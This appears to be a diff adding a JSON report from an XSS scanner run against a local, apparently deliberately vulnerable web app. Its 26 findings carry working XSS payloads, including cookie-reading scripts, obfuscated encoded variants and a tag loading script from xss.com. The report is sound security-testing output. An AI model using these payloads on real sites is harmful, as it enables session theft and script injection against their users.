@@ -1,0 +1,418 @@
+{
+  "generated_at": "2026-02-16T13:55:10.552406+00:00",
+  "summary": {
+    "findings_count": 26
+  },
+  "findings": [
+    {
+      "type": "xss_param",
+      "url": "http://localhost:3000/iframei.php",
+      "method": "GET",
+      "param": null,
+      "payload": "\"><iframe%20src=\"http://google.com\"%%203E",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 74,
+      "payload_samples": [
+        "\"><iframe%20src=\"http://google.com\"%%203E",
+        "<script>xhr=new ActiveXObject(%22Msxml2.XMLHTTP%22);xhr.open(%22GET%22,%22/xssme2%22,true);xhr.onreadystatechange=function(){if(xhr.readyState==4%26%26xhr.status==200){alert(xhr.responseText.match(/'([^']%2b)/)[1])}};xhr.send();</script>",
+        "<<scr\\0ipt/src=http://xss.com/xss.js></script"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "xss_param",
+      "url": "http://localhost:3000/iframei.php",
+      "method": "GET",
+      "param": null,
+      "payload": "%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E",
+      "indicator": "attr_ctx",
+      "status_code": 200,
+      "count": 32,
+      "payload_samples": [
+        "%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E",
+        "' onmouseover=alert(/XSS/)",
+        "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "xss_param",
+      "url": "http://localhost:3000/xss_eval.php",
+      "method": "GET",
+      "param": null,
+      "payload": "<script>Object.defineProperties(window, {Safe: {value: {get: function() {return document.cookie}}}});alert(Safe.get())</script>",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 106,
+      "payload_samples": [
+        "<script>Object.defineProperties(window, {Safe: {value: {get: function() {return document.cookie}}}});alert(Safe.get())</script>",
+        "' onmouseover=alert(/XSS/)",
+        "<script>var x = document.createElement('iframe');document.body.appendChild(x);var xhr = x.contentWindow.XMLHttpRequest();xhr.open('GET', 'http://xssme.html5sec.org/xssme2', true);xhr.onload = function() { alert(xhr.responseText.match(/cookie = '(.*?)'/)[1]) };xhr.send();</script>"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/htmli_get.php",
+      "method": "GET",
+      "param": null,
+      "payload": "<%73%63%72%69%70%74> %64 = %64%6f%63%75%6d%65%6e%74%2e%63%72%65%61%74%65%45%6c%65%6d%65%6e%74(%22%64%69%76%22); %64%2e%61%70%70%65%6e%64%43%68%69%6c%64(%64%6f%63%75%6d%65%6e%74%2e%68%65%61%64%2e%63%6c%6f%6e%65%4e%6f%64%65(%74%72%75%65)); %61%6c%65%72%74(%64%2e%69%6e%6e%65%72%48%54%4d%4c%2e%6d%61%74%63%68(%22%63%6f%6f%6b%69%65 = '(%2e%2a%3f)'%22)[%31]); </%73%63%72%69%70%74>",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 74,
+      "payload_samples": [
+        "<%73%63%72%69%70%74> %64 = %64%6f%63%75%6d%65%6e%74%2e%63%72%65%61%74%65%45%6c%65%6d%65%6e%74(%22%64%69%76%22); %64%2e%61%70%70%65%6e%64%43%68%69%6c%64(%64%6f%63%75%6d%65%6e%74%2e%68%65%61%64%2e%63%6c%6f%6e%65%4e%6f%64%65(%74%72%75%65)); %61%6c%65%72%74(%64%2e%69%6e%6e%65%72%48%54%4d%4c%2e%6d%61%74%63%68(%22%63%6f%6f%6b%69%65 = '(%2e%2a%3f)'%22)[%31]); </%73%63%72%69%70%74>",
+        "'<script>window.onload=function(){document.forms[0].message.value='1';}</script>",
+        "<script>alert(document.getElementsByTagName('html')[0].innerHTML.match(/'([^']%2b)/)[1])</script>"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/htmli_get.php",
+      "method": "GET",
+      "param": null,
+      "payload": "%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E",
+      "indicator": "attr_ctx",
+      "status_code": 200,
+      "count": 32,
+      "payload_samples": [
+        "%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E",
+        "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+        "' onmouseover=alert(/XSS/)"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/htmli_post.php",
+      "method": "POST",
+      "param": null,
+      "payload": "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+      "indicator": "attr_ctx",
+      "status_code": 200,
+      "count": 32,
+      "payload_samples": [
+        "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+        "<iframe src=/ onload=eval(unescape(this.name.replace(/\\/g,null))) name=fff%253Dnew%2520this.contentWindow.window.XMLHttpRequest%2528%2529%253Bfff.open%2528%2522GET%2522%252C%2522xssme2%2522%2529%253Bfff.onreadystatechange%253Dfunction%2528%2529%257Bif%2520%2528fff.readyState%253D%253D4%2520%2526%2526%2520fff.status%253D%253D200%2529%257Balert%2528fff.responseText%2529%253B%257D%257D%253Bfff.send%2528%2529%253B></iframe>",
+        "<img src=http://www.google.fr/images/srpr/logo3w.png onload=alert(this.ownerDocument.cookie) width=0 height= 0 /> #"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/htmli_post.php",
+      "method": "POST",
+      "param": null,
+      "payload": "\"><iframe%20src=\"http://google.com\"%%203E",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 74,
+      "payload_samples": [
+        "\"><iframe%20src=\"http://google.com\"%%203E",
+        "'<script>window.onload=function(){document.forms[0].message.value='1';}</script>",
+        "<script>alert(document.documentElement.innerHTML.match(/'([^']%2b)/)[1])</script>"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/xss_get.php",
+      "method": "GET",
+      "param": null,
+      "payload": "\"><iframe%20src=\"http://google.com\"%%203E",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 74,
+      "payload_samples": [
+        "\"><iframe%20src=\"http://google.com\"%%203E",
+        "<script> document.getElementById(%22safe123%22).setCapture(); document.getElementById(%22safe123%22).click(); </script>",
+        "'<script>window.onload=function(){document.forms[0].message.value='1';}</script>"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/xss_get.php",
+      "method": "GET",
+      "param": null,
+      "payload": "' onmouseover=alert(/XSS/)",
+      "indicator": "attr_ctx",
+      "status_code": 200,
+      "count": 32,
+      "payload_samples": [
+        "' onmouseover=alert(/XSS/)",
+        "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+        "%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "xss_stored",
+      "url": "http://localhost:3000/htmli_stored.php",
+      "method": "GET",
+      "param": null,
+      "payload": "<<scr\\0ipt/src=http://xss.com/xss.js></script",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 103,
+      "payload_samples": [
+        "<<scr\\0ipt/src=http://xss.com/xss.js></script",
+        "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+        "%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/xss_json.php",
+      "method": "GET",
+      "param": null,
+      "payload": "<script> document.getElementById(%22safe123%22).setCapture(); document.getElementById(%22safe123%22).click(); </script>",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 106,
+      "payload_samples": [
+        "<script> document.getElementById(%22safe123%22).setCapture(); document.getElementById(%22safe123%22).click(); </script>",
+        "' onmouseover=alert(/XSS/)",
+        "<script>(function() {var event = document.createEvent(%22MouseEvents%22);event.initMouseEvent(%22click%22, true, true, window, 0, 0, 0, 0, 0, false, false, false, false, 0, null);var fakeData = [event, {isTrusted: true}, event];arguments.__defineGetter__('0', function() { return fakeData.pop(); });alert(Safe.get.apply(null, arguments));})();</script>"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n \n<head>\n   \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Archit"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/xss_href-2.php",
+      "method": "GET",
+      "param": null,
+      "payload": "' onmouseover=alert(/XSS/)",
+      "indicator": "attr_ctx",
+      "status_code": 200,
+      "count": 32,
+      "payload_samples": [
+        "' onmouseover=alert(/XSS/)",
+        "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+        "%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/xss_href-2.php",
+      "method": "GET",
+      "param": null,
+      "payload": "\"><iframe%20src=\"http://google.com\"%%203E",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 74,
+      "payload_samples": [
+        "\"><iframe%20src=\"http://google.com\"%%203E",
+        "<script>var x = document.createElement('iframe');document.body.appendChild(x);var xhr = x.contentWindow.XMLHttpRequest();xhr.open('GET', 'http://xssme.html5sec.org/xssme2', true);xhr.onload = function() { alert(xhr.responseText.match(/cookie = '(.*?)'/)[1]) };xhr.send();</script>",
+        "<<scr\\0ipt/src=http://xss.com/xss.js></script"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n\n<head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/xss_post.php",
+      "method": "POST",
+      "param": null,
+      "payload": "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+      "indicator": "attr_ctx",
+      "status_code": 200,
+      "count": 32,
+      "payload_samples": [
+        "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+        "%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E",
+        "' onmouseover=alert(/XSS/)"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "xss_form",
+      "url": "http://localhost:3000/xss_post.php",
+      "method": "POST",
+      "param": null,
+      "payload": "<<scr\\0ipt/src=http://xss.com/xss.js></script",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 74,
+      "payload_samples": [
+        "<<scr\\0ipt/src=http://xss.com/xss.js></script",
+        "<script>var script = document.getElementsByTagName('script')[0]; var clone = script.childNodes[0].cloneNode(true); var ta = document.createElement('textarea'); ta.appendChild(clone); alert(ta.value.match(/cookie = '(.*?)'/)[1])</script>",
+        "\"><iframe%20src=\"http://google.com\"%%203E"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "xss_stored",
+      "url": "http://localhost:3000/xss_stored_1.php",
+      "method": "GET",
+      "param": null,
+      "payload": "<<scr\\0ipt/src=http://xss.com/xss.js></script",
+      "indicator": "script_ctx",
+      "status_code": 200,
+      "count": 103,
+      "payload_samples": [
+        "<<scr\\0ipt/src=http://xss.com/xss.js></script",
+        "'%22--%3E%3C/style%3E%3C/script%3E%3Cscript%3Eshadowlabs(0x000045)%3C/script%3E",
+        "%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E"
+      ],
+      "response_snippet": "<!DOCTYPE html>\n<html>\n    \n<head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?famil"
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/htmli_get.php",
+      "method": "GET",
+      "param": null,
+      "payload": "\"><script>window.__XSS_CANARY__=\"{CANARY}\";</script>",
+      "indicator": "dom_global_flag",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "\"><script>window.__XSS_CANARY__=\"{CANARY}\";</script>",
+        "<svg onload=\"window.__XSS_CANARY__='{CANARY}'\"></svg>",
+        "\"><img src=x onerror=\"window.__XSS_CANARY__='{CANARY}'\">"
+      ],
+      "response_snippet": "<html><head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects+Daughter\""
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/sqli_2.php",
+      "method": "GET",
+      "param": null,
+      "payload": "<svg onload=\"window.__XSS_CANARY__='{CANARY}'\"></svg>",
+      "indicator": "dom_global_flag",
+      "status_code": 200,
+      "count": 2,
+      "payload_samples": [
+        "<svg onload=\"window.__XSS_CANARY__='{CANARY}'\"></svg>",
+        "</script><script>window.__XSS_CANARY__=\"{CANARY}\"</script>"
+      ],
+      "response_snippet": "<html><head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects+Daughter\""
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/xss_get.php",
+      "method": "GET",
+      "param": null,
+      "payload": "\"><script>window.__XSS_CANARY__=\"{CANARY}\";</script>",
+      "indicator": "dom_global_flag",
+      "status_code": 200,
+      "count": 4,
+      "payload_samples": [
+        "\"><script>window.__XSS_CANARY__=\"{CANARY}\";</script>",
+        "<svg onload=\"window.__XSS_CANARY__='{CANARY}'\"></svg>",
+        "\"><img src=x onerror=\"window.__XSS_CANARY__='{CANARY}'\">"
+      ],
+      "response_snippet": "<html><head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects+Daughter\""
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/xss_json.php",
+      "method": "GET",
+      "param": null,
+      "payload": "';localStorage.setItem(\"x\",\"{CANARY}\")//",
+      "indicator": "dom_storage",
+      "status_code": 200,
+      "count": 2,
+      "payload_samples": [
+        "';localStorage.setItem(\"x\",\"{CANARY}\")//",
+        "\";sessionStorage.setItem(\"y\",\"{CANARY}\")//"
+      ],
+      "response_snippet": "<html><head>\n   \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects+Daughter\">-->\n"
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/xss_json.php",
+      "method": "GET",
+      "param": null,
+      "payload": "</script><script>window.__XSS_CANARY__=\"{CANARY}\"</script>",
+      "indicator": "dom_global_flag",
+      "status_code": 200,
+      "count": 1,
+      "payload_samples": [
+        "</script><script>window.__XSS_CANARY__=\"{CANARY}\"</script>"
+      ],
+      "response_snippet": "<html><head>\n   \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects+Daughter\">-->\n"
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/xss_href-2.php",
+      "method": "GET",
+      "param": null,
+      "payload": ";window.__XSS_CANARY__=\"{CANARY}\";document.body.insertAdjacentHTML('afterbegin','<x-canary data-t=\"{CANARY}\"></x-canary>');//",
+      "indicator": "dom_storage",
+      "status_code": 200,
+      "count": 5,
+      "payload_samples": [
+        ";window.__XSS_CANARY__=\"{CANARY}\";document.body.insertAdjacentHTML('afterbegin','<x-canary data-t=\"{CANARY}\"></x-canary>');//",
+        "javascript:window.__XSS_CANARY__=\"{CANARY}\";document.title=\"{CANARY}\"",
+        "<svg onload=\"window.__XSS_CANARY__='{CANARY}'\"></svg>"
+      ],
+      "response_snippet": "<html><head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects+Daughter\">-->\n<li"
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/xss_href-2.php",
+      "method": "GET",
+      "param": null,
+      "payload": "\"><script>window.__XSS_CANARY__=\"{CANARY}\";</script>",
+      "indicator": "dom_global_flag",
+      "status_code": 200,
+      "count": 3,
+      "payload_samples": [
+        "\"><script>window.__XSS_CANARY__=\"{CANARY}\";</script>",
+        "\"><img src=x onerror=\"window.__XSS_CANARY__='{CANARY}'\">",
+        "</script><script>window.__XSS_CANARY__=\"{CANARY}\"</script>"
+      ],
+      "response_snippet": "<html><head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects+Daughter\">-->\n<li"
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/iframei.php",
+      "method": "GET",
+      "param": null,
+      "payload": ";window.__XSS_CANARY__=\"{CANARY}\";document.body.insertAdjacentHTML('afterbegin','<x-canary data-t=\"{CANARY}\"></x-canary>');//",
+      "indicator": "dom_storage",
+      "status_code": 200,
+      "count": 8,
+      "payload_samples": [
+        ";window.__XSS_CANARY__=\"{CANARY}\";document.body.insertAdjacentHTML('afterbegin','<x-canary data-t=\"{CANARY}\"></x-canary>');//",
+        "javascript:window.__XSS_CANARY__=\"{CANARY}\";document.title=\"{CANARY}\"",
+        "\"><script>window.__XSS_CANARY__=\"{CANARY}\";</script>"
+      ],
+      "response_snippet": "<html><head>\n\n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects+Daughter\">-->\n<li"
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/xss_eval.php",
+      "method": "GET",
+      "param": null,
+      "payload": ";window.__XSS_CANARY__=\"{CANARY}\";document.body.insertAdjacentHTML('afterbegin','<x-canary data-t=\"{CANARY}\"></x-canary>');//",
+      "indicator": "dom_storage",
+      "status_code": 200,
+      "count": 7,
+      "payload_samples": [
+        ";window.__XSS_CANARY__=\"{CANARY}\";document.body.insertAdjacentHTML('afterbegin','<x-canary data-t=\"{CANARY}\"></x-canary>');//",
+        "javascript:window.__XSS_CANARY__=\"{CANARY}\";document.title=\"{CANARY}\"",
+        "\"><script>window.__XSS_CANARY__=\"{CANARY}\";</script>"
+      ],
+      "response_snippet": "<html><head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects+Daughter\""
+    },
+    {
+      "type": "xss_dom",
+      "url": "http://localhost:3000/xss_eval.php",
+      "method": "GET",
+      "param": null,
+      "payload": "</script><script>window.__XSS_CANARY__=\"{CANARY}\"</script>",
+      "indicator": "dom_global_flag",
+      "status_code": 200,
+      "count": 1,
+      "payload_samples": [
+        "</script><script>window.__XSS_CANARY__=\"{CANARY}\"</script>"
+      ],
+      "response_snippet": "<html><head>\n        \n<meta http-equiv=\"Content-Type\" content=\"text/html; charset=UTF-8\">\n\n<!--<link rel=\"stylesheet\" type=\"text/css\" href=\"https://fonts.googleapis.com/css?family=Architects+Daughter\""
+    }
+  ]
+}
